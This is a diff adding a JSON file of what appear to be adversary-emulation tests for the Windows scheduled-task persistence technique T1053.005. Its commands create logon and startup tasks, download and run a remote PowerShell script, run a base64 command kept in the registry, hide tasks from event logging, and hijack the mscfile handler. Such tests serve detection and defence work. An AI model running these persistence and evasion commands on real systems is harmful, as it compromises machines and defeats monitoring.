@@ -1,0 +1,79 @@
+{
+  "ID": "T1053.005",
+  "Title": "Scheduled Task/Job: Scheduled Task",
+  "Description": "This technique abuses the Windows Task Scheduler (schtasks, the ScheduledTask PowerShell module, or the underlying WMI/XML task registration APIs) to execute malicious commands on a trigger such as logon, startup, or a set schedule, often for persistence or remote execution.",
+  "atomic_tests": [
+    {
+      "title": "Scheduled Task Startup Script",
+      "auto_generated_guid": "fec27f65-db86-4c2d-b66c-61945aee87c2",
+      "description": "Uses schtasks to create scheduled tasks that launch calc.exe on user logon and on system startup.",
+      "command": "schtasks /create /tn \"T1053_005_OnLogon\" /sc onlogon /tr \"cmd.exe /c calc.exe\"\nschtasks /create /tn \"T1053_005_OnStartup\" /sc onstart /ru system /tr \"cmd.exe /c calc.exe\""
+    },
+    {
+      "title": "Scheduled task Local",
+      "auto_generated_guid": "42f53695-ad4a-4546-abb6-7d837f644a71",
+      "description": "Uses SCHTASKS /Create to schedule a one-time local task that runs a specified command at a given time.",
+      "command": "SCHTASKS /Create /SC ONCE /TN spawn /TR #{task_command} /ST #{time}"
+    },
+    {
+      "title": "Scheduled task Remote",
+      "auto_generated_guid": "2e5eac3e-327b-4a88-a0c0-c4057039a8dd",
+      "description": "Uses SCHTASKS with remote credentials to create a daily scheduled task on a remote system.",
+      "command": "SCHTASKS /Create /S #{target} /RU #{user_name} /RP #{password} /TN \"Atomic task\" /TR \"#{task_command}\" /SC daily /ST #{time}"
+    },
+    {
+      "title": "Powershell Cmdlet Scheduled Task",
+      "auto_generated_guid": "af9fd58f-c4ac-4bf2-a9ba-224b71ff25fd",
+      "description": "Uses native PowerShell ScheduledTask cmdlets to register a scheduled task that runs at logon with administrator privileges.",
+      "command": "$Action = New-ScheduledTaskAction -Execute \"calc.exe\"\n$Trigger = New-ScheduledTaskTrigger -AtLogon\n$User = New-ScheduledTaskPrincipal -GroupId \"BUILTIN\\Administrators\" -RunLevel Highest\n$Set = New-ScheduledTaskSettingsSet\n$object = New-ScheduledTask -Action $Action -Principal $User -Trigger $Trigger -Settings $Set\nRegister-ScheduledTask AtomicTask -InputObject $object"
+    },
+    {
+      "title": "Task Scheduler via VBA",
+      "auto_generated_guid": "ecd3fa21-7792-41a2-8726-2c5c673414d3",
+      "description": "Uses an Office VBA macro that calls the Windows API to schedule a task that launches notepad.exe shortly after execution.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing) \nInvoke-MalDoc -macroFile \"PathToAtomicsFolder\\T1053.005\\src\\T1053.005-macrocode.txt\" -officeProduct \"#{ms_product}\" -sub \"Scheduler\""
+    },
+    {
+      "title": "WMI Invoke-CimMethod Scheduled Task",
+      "auto_generated_guid": "e16b3b75-dc9e-4cde-a23d-dfa2d0507b3b",
+      "description": "Uses the WMI PS_ScheduledTask class via Invoke-CimMethod to register a scheduled task directly from an XML definition, bypassing the Register-ScheduledTask cmdlet.",
+      "command": "$xml = [System.IO.File]::ReadAllText(\"#{xml_path}\")\nInvoke-CimMethod -ClassName PS_ScheduledTask -NameSpace \"Root\\Microsoft\\Windows\\TaskScheduler\" -MethodName \"RegisterByXml\" -Arguments @{ Force = $true; Xml =$xml; }"
+    },
+    {
+      "title": "Scheduled Task Executing Base64 Encoded Commands From Registry",
+      "auto_generated_guid": "e895677d-4f06-49ab-91b6-ae3742d0a2ba",
+      "description": "Stores a base64-encoded command in the registry and creates a daily scheduled task that decodes and runs it via PowerShell, mirroring a technique used by Qakbot.",
+      "command": "reg add HKCU\\SOFTWARE\\ATOMIC-T1053.005 /v test /t REG_SZ /d cGluZyAxMjcuMC4wLjE= /f\nschtasks.exe /Create /F /TN \"ATOMIC-T1053.005\" /TR \"cmd /c start /min \\\"\\\" powershell.exe -Command IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\\\SOFTWARE\\\\ATOMIC-T1053.005).test)))\" /sc daily /st #{time}"
+    },
+    {
+      "title": "Import XML Schedule Task with Hidden Attribute",
+      "auto_generated_guid": "cd925593-fbb4-486d-8def-16cbdf944bf4",
+      "description": "Registers a scheduled task from an XML definition that includes a hidden-task attribute, a technique observed in Trickbot and Industroyer2.",
+      "command": "$xml = [System.IO.File]::ReadAllText(\"#{xml_path}\")\nInvoke-CimMethod -ClassName PS_ScheduledTask -NameSpace \"Root\\Microsoft\\Windows\\TaskScheduler\" -MethodName \"RegisterByXml\" -Arguments @{ Force = $true; Xml =$xml; }"
+    },
+    {
+      "title": "PowerShell Modify A Scheduled Task",
+      "auto_generated_guid": "dda6fc7b-c9a6-4c18-b98d-95ec6542af6d",
+      "description": "Creates a scheduled task and then modifies its action to run a different executable, demonstrating post-creation tampering with a registered task.",
+      "command": "$Action = New-ScheduledTaskAction -Execute \"cmd.exe\"\n$Trigger = New-ScheduledTaskTrigger -AtLogon\n$User = New-ScheduledTaskPrincipal -GroupId \"BUILTIN\\Administrators\" -RunLevel Highest\n$Set = New-ScheduledTaskSettingsSet\n$object = New-ScheduledTask -Action $Action -Principal $User -Trigger $Trigger -Settings $Set\nRegister-ScheduledTask AtomicTaskModifed -InputObject $object\n$NewAction = New-ScheduledTaskAction -Execute \"Notepad.exe\"\nSet-ScheduledTask \"AtomicTaskModifed\" -Action $NewAction"
+    },
+    {
+      "title": "Scheduled Task (\"Ghost Task\") via Registry Key Manipulation",
+      "auto_generated_guid": "704333ca-cc12-4bcf-9916-101844881f54",
+      "description": "Uses the GhostTask utility to create a scheduled task by directly manipulating Task Scheduler registry keys, avoiding the Event 4698 logging generated by conventional task creation.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" \\\\#{target} -accepteula -s \"cmd.exe\"\n\"PathToAtomicsFolder\\..\\ExternalPayloads\\GhostTask.exe\" \\\\#{target} add #{task_name} \"cmd.exe\" \"/c #{task_command}\" #{user_name} logon"
+    },
+    {
+      "title": "Scheduled Task Persistence via CompMgmt.msc",
+      "auto_generated_guid": "8fcfa3d5-ea7d-4e1c-bd3e-3c4ed315b7d2",
+      "description": "Hijacks the mscfile registry handler and creates a scheduled task that triggers compmgmt.msc on logon, causing the malicious payload to run whenever the Computer Management console opens.",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /ve /t REG_EXPAND_SZ /d \"c:\\windows\\System32\\#{payload}\" /f\nschtasks /Create /TN \"#{task_name}\" /TR \"compmgmt.msc\" /SC ONLOGON /RL HIGHEST /F\nECHO Let's open the Computer Management console now...\ncompmgmt.msc"
+    },
+    {
+      "title": "Scheduled Task Persistence via Eventviewer.msc",
+      "auto_generated_guid": "02124c37-767e-4b76-9383-c9fc366d9d4c",
+      "description": "Hijacks the mscfile registry handler and creates a scheduled task tied to eventvwr.msc so the malicious payload runs whenever the Event Viewer console opens.",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Classes\\mscfile\\shell\\open\\command\" /ve /t REG_EXPAND_SZ /d \"c:\\windows\\System32\\#{payload}\" /f\nschtasks /Create /TN \"#{task_name}\" /TR \"eventvwr.msc\" /SC ONLOGON /RL HIGHEST /F\nECHO Let's run the schedule task ...\nschtasks /Run /TN \"EventViewerBypass\""
+    }
+  ]
+}
